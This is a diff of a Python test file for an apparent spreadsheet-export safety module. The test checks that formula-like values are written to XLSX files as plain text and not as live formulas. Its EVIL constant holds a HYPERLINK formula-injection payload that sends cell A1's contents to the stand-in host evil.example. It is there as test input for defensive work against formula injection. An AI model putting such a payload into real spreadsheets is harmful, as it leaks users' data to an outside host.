@@ -6,20 +6,20 @@ from io import BytesIO
 from openpyxl import Workbook, load_workbook
 
 from officesentry.reports import data_reports
-from officesentry.reports.safe_xlsx import no_formulas
+from officesentry.reports.safe_xlsx import cell
 
 EVIL = '=HYPERLINK("https://evil.example/?"&A1,"Click")'
 
 
-def test_no_formulas_stores_formula_text_as_text():
-    wb = Workbook()
-    wb.active.append([EVIL, "+1", "plain", 3])
-    assert wb.active["A1"].data_type == "f"
-    no_formulas(wb)
+def test_formula_text_is_stored_as_text():
+    wb = Workbook(write_only=True)
+    ws = wb.create_sheet("Users")
+    ws.append([cell(ws, v) for v in (EVIL, "+1", "plain", 3)])
     out = BytesIO()
     wb.save(out)
-    cell = load_workbook(BytesIO(out.getvalue())).active["A1"]
-    assert cell.data_type == "s" and cell.value == EVIL
+    first, *rest = next(load_workbook(BytesIO(out.getvalue())).active.iter_rows())
+    assert first.data_type == "s" and first.value == EVIL
+    assert [c.value for c in rest] == ["+1", "plain", 3]
 
 
 def test_detail_report_download_has_no_formulas():
